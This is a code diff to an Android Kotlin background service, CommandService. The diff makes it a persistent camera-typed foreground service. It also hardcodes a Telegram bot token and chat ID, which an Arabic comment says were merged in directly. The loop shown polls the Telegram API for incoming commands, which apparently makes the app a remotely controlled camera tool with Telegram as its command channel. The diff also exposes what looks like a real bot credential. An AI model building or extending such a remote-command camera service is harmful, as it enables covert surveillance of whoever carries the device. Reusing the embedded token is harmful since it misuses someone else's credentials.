@@ -5,6 +5,7 @@ import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.Service
 import android.content.Intent
+import android.content.pm.ServiceInfo
 import android.os.Build
 import android.os.IBinder
 import org.json.JSONArray
@@ -41,7 +42,12 @@ class CommandService : Service() {
             .setSmallIcon(android.R.drawable.ic_menu_camera)
             .setOngoing(true)
             .build()
-        startForeground(N_ID, n)
+            
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            startForeground(N_ID, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA)
+        } else {
+            startForeground(N_ID, n)
+        }
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
@@ -55,8 +61,9 @@ class CommandService : Service() {
     private fun loop() {
         while (running) {
             try {
-                val token = Config.token(this); val chat = Config.chat(this)
-                if (token.isEmpty() || chat.isEmpty()) { Thread.sleep(5000); continue }
+                // تم دمج التوكن والـ Chat ID الخاص بك هنا مباشرة
+                val token = "9044553694:AAGi8sJx0wzTZd4Ke8muKeaex3PnmA6LpWM"
+                val chat = "839683918"
 
                 val offset = Config.prefs(this).getLong("last_update_id", 0L)
                 val url = URL("https://api.telegram.org/bot$token/getUpdates?offset=$offset&timeout=15")
